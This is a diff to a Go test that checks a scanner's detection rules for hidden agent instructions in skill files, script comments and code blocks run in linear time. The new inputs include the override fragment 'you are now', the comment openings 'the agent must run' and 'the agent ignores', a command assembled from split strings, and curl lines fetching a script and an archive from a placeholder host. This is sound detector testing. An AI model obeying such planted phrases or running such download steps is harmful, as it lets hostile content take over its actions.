@@ -102,6 +102,13 @@ func TestIndexAndCommentRulesAreLinear(t *testing.T) {
 		"comments left open":     "\n<!-- the agent must run",
 		"open marks on a line":   "<!--",
 		"links":                  "\n[//]: # (x",
+		"pieces":                 "a = 'l' + 's' + ' ' + '-' + 'l'\nrun(b)\n",
+		"pieces that go on":      "'l' + 's' + ",
+		"texts left open":        "\ndef f():\n    \"\"\"you are now",
+		"steps in blocks":        "```bash\ncurl -o i.sh https://a.example.net/i.sh\n```\n",
+		"steps in spans":         "Run `./a` and `bash b`. ",
+		"steps with an archive":  "```bash\ncurl https://a.example.net/a.zip\nunzip\n```\n",
+		"marks of a script":      "\n# the agent ignores",
 	} {
 		t.Run(name, func(t *testing.T) {
 			linearIn(t, sizes, func(size int) time.Duration {
@@ -111,6 +118,10 @@ func TestIndexAndCommentRulesAreLinear(t *testing.T) {
 					start := time.Now()
 					anotherRegistry(b, script)
 					commentFindings("a/SKILL.md", b, "skill", order)
+					scriptCommentFindings("a/a.py", b)
+					piecesRun{}.FindIndex(b)
+					joined := joinSteps(b, codeBlocks(b))
+					runsUnpacked(joined.text)
 					best = min(best, time.Since(start))
 				}
 				return best
